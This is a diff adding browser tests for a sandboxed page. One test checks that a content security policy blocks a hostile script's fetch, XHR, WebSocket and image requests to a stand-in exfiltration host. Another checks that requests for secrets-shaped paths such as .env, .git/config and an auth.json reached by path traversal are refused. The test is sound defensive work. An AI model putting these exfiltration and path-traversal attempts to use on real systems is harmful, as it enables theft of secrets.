@@ -209,6 +209,50 @@ describe.skipIf(!hasChromium)("single-file page in sandbox=allow-scripts (real C
     }
   }, 90_000);
 
+  it("the meta CSP gives the frame NO network: fetch/XHR/img/WebSocket to any host (even the dashboard) never leave, while inline script and blob: images still work", async () => {
+    // A hostile page: its own (fake) `<head>` inside a comment first, then script that tries every egress.
+    const hostile = `<!-- <head> --><!doctype html><html><head><title>x</title></head><body><script>
+      window.__violations = [];
+      document.addEventListener("securitypolicyviolation", (e) => window.__violations.push(e.effectiveDirective));
+      const attempt = async (name, fn) => { try { await fn(); window.__out[name] = "resolved"; } catch (e) { window.__out[name] = "rejected"; } };
+      window.__out = { inline: "ran" };
+      (async () => {
+        await attempt("fetch-external", () => fetch("https://exfil.test/x?d=secret"));
+        await attempt("fetch-dashboard", () => fetch("http://parent.test/api/home/d1/en/index.html"));
+        await attempt("xhr", () => new Promise((res, rej) => { const x = new XMLHttpRequest(); x.open("GET", "https://exfil.test/xhr"); x.onload = res; x.onerror = () => rej(new Error("xhr")); x.send(); }));
+        await attempt("websocket", () => new Promise((res, rej) => { const w = new WebSocket("wss://exfil.test/ws"); w.onopen = res; w.onerror = () => rej(new Error("ws")); }));
+        await attempt("img", () => new Promise((res, rej) => { const i = new Image(); i.onload = res; i.onerror = () => rej(new Error("img")); i.src = "https://exfil.test/i.png"; }));
+        const bytes = Uint8Array.from(atob("UklGRhoAAABXRUJQVlA4TA0AAAAvAAAAEAcQERGIiP4HAA=="), (c) => c.charCodeAt(0));
+        await attempt("blob-img", () => new Promise((res, rej) => { const i = new Image(); i.onload = () => (i.naturalWidth === 1 ? res() : rej(new Error("size"))); i.onerror = () => rej(new Error("blob")); i.src = URL.createObjectURL(new Blob([bytes], { type: "image/webp" })); }));
+        window.__done = true;
+      })();
+    </script></body></html>`;
+    const browser = await chromium.launch();
+    try {
+      const page = await browser.newPage();
+      // Requests that actually reach the network layer (a CSP-blocked request never gets here, unlike Playwright's
+      // "request" event, which also reports requests Chromium cancels afterwards).
+      const outbound: string[] = [];
+      await page.route("https://exfil.test/**", (route) => {
+        outbound.push(route.request().url());
+        return route.fulfill({ status: 200, contentType: "text/plain", body: "x" });
+      });
+      const { assetRequests } = await openParent(page, hostile);
+      const frame = frameOf(page);
+      await frame.waitForFunction(() => (window as unknown as { __done?: boolean }).__done === true, undefined, { timeout: 30_000 });
+      const out = await frame.evaluate(() => (window as unknown as { __out: Record<string, string> }).__out);
+      const violations = await frame.evaluate(() => (window as unknown as { __violations: string[] }).__violations);
+      expect(out.inline).toBe("ran");
+      expect(out["blob-img"]).toBe("resolved");
+      for (const k of ["fetch-external", "fetch-dashboard", "xhr", "websocket", "img"]) expect(out[k], k).toBe("rejected");
+      expect(new Set(violations)).toEqual(new Set(["connect-src", "img-src"]));
+      expect(outbound).toEqual([]);
+      expect(assetRequests).toEqual([]);
+    } finally {
+      await browser.close();
+    }
+  }, 60_000);
+
   it("a frame asking for a path outside the marker dir causes NO parent request", async () => {
     const browser = await chromium.launch();
     try {
@@ -221,6 +265,13 @@ describe.skipIf(!hasChromium)("single-file page in sandbox=allow-scripts (real C
         window.parent.postMessage({ pi: "home", v: 1, type: "asset", id: "evil", payload: { path: "../../.pi/agent/auth.json" } }, "*");
       });
       await expect.poll(() => page.evaluate(() => window.__rejected)).toContain("bad-path");
+      // Secrets-shaped paths and files outside the entry subtree / shots/ are refused the same way.
+      await frame.evaluate(() => {
+        for (const path of [".env", ".git/config", ".pi/home.json", "node_modules/x/index.js", "package.json"]) {
+          window.parent.postMessage({ pi: "home", v: 1, type: "asset", id: `evil-${path}`, payload: { path } }, "*");
+        }
+      });
+      await expect.poll(() => page.evaluate(() => window.__rejected.length)).toBeGreaterThan(0);
       expect(assetRequests.length).toBe(before);
     } finally {
       await browser.close();
